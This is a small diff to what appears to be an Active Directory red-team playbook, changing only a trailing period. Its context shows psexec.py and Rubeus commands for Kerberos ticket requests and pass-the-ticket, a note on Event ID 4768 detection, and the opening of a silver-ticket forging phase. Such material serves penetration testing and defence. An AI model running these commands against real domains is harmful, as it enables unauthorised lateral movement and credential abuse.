@@ -129,7 +129,7 @@ psexec.py -k -no-pass "$DOMAIN/approved.user@$TARGET" 'whoami'
 .\Rubeus.exe asktgs /service:cifs/ws01.corp.example.local /ptt /nowrap
 klist
 ```
-Event ID 4768 is expected for `asktgt`/`getTGT.py`; RC4 (`0x17`) stands out in AES-normal domains.
+Event ID 4768 is expected for `asktgt`/`getTGT.py`; RC4 (`0x17`) stands out in AES-normal domains
 ---
 ## Phase 5 — Silver Ticket (Service-Specific Forged TGS)
 Silver tickets forge a TGS using the target service account key. They are scoped to a service/SPN, e.g., `cifs/ws01`, `host/ws01`, `http/ws01`, `wsman/ws01`, `MSSQLSvc/sql01:1433`, or `ldap/dc01`.
